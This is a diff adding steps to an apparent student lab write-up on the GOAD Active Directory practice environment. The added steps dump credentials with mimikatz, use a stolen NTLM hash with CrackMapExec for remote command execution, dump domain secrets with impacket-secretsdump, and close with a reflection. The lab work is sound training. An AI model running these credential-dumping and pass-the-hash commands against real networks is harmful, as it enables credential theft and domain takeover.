@@ -138,6 +138,53 @@ Assuming we know that catelyn.stark has local admin, we can use her account to d
 
 ![image](https://github.com/user-attachments/assets/25dc50e1-8a12-41d9-9714-a2fb1bf31b20)
 
-4. 
+4. Then run the following: 
+
+```
+Sekurlsa::logonpasswords
+```
+
+5. Take notes from our output.txt file: 
+
+![image](https://github.com/user-attachments/assets/5441e47a-3bb6-41fc-95b5-b843fd5a9017)
+
+![image](https://github.com/user-attachments/assets/9d2e23e3-d936-42d8-9787-0b0a2ae5df6e)
+
+![image](https://github.com/user-attachments/assets/54f7aa4d-9862-4569-be28-edc9ca5b8d0d)
+
+If you go back to the map in Bloodhound, you will see that the user robb.stark has Domain Access to the kingdom. Therefore, we can use the NTLM Hash for robb.stark to dump DC passwords. But before we do that, let’s prove our theory by using CrackMapExec to run commands remotely and seeing if we truly have pwned the domain. This can be done using the two commands below.
+
+6. Check if we have pwned the domain: 
+
+```
+crackmapexec smb north.sevenkingdoms.local -u robb.stark -H :robb-hash-value-here -d north.sevenkingdoms.local
+```
+
+![image](https://github.com/user-attachments/assets/5ad6f46d-5bfb-404f-b6d6-d7bacea823d4)
+
+7. Now lets try running a remote command: 
+
+```
+crackmapexec smb north.sevenkingdoms.local -u robb.stark -H :robb-hash-value-here -d north.sevenkingdoms.local -x ipconfig
+```
+
+![image](https://github.com/user-attachments/assets/8198e4ab-5390-4ef1-88f3-397b12b1759c)
+
+8. Next we can dump credentials using the following command: 
+
+```
+impacket-secretdump north.sevenkingdoms.local/robb.stark@north.sevenkingdoms.local -hashes ‘:robb-hash-here’
+```
+
+![image](https://github.com/user-attachments/assets/a64141b6-6888-4394-9cc9-2cb9120699dd)
+
+![image](https://github.com/user-attachments/assets/546e9bbb-2a09-49b7-9060-8f9b0f778fd3)
+
+![image](https://github.com/user-attachments/assets/841beb94-f2e4-4321-832f-379a30b43570)
 
 
+## Task 5 - Reflection
+
+This lab helped me understand how attackers can go from a regular domain user to getting full control of a network using tools like SharpHound and Bloodhound. I learned how to collect data from a Windows server using SharpHound, move it to my kali machine and then load it into BloodHound to see how different users and groups are connected. One thing that went well was finding a path from a low-privileged user to Domain Admin, which showed us how easy it can be to move through a network if someone's permissions aren’t set up correctly. 
+
+I did run into a couple issues, like using the wrong command flags when trying to dump hashes with the ‘impacket-secretsdump’. Figuring out how to fix that helped me understand the tools a little bit better. I also had to revert all my GOAD VMs to their base snapshots in order to be able to log into a brandon.stark. Overall, this lab taught me an interesting way on how attacks can find weak spots in a network. 
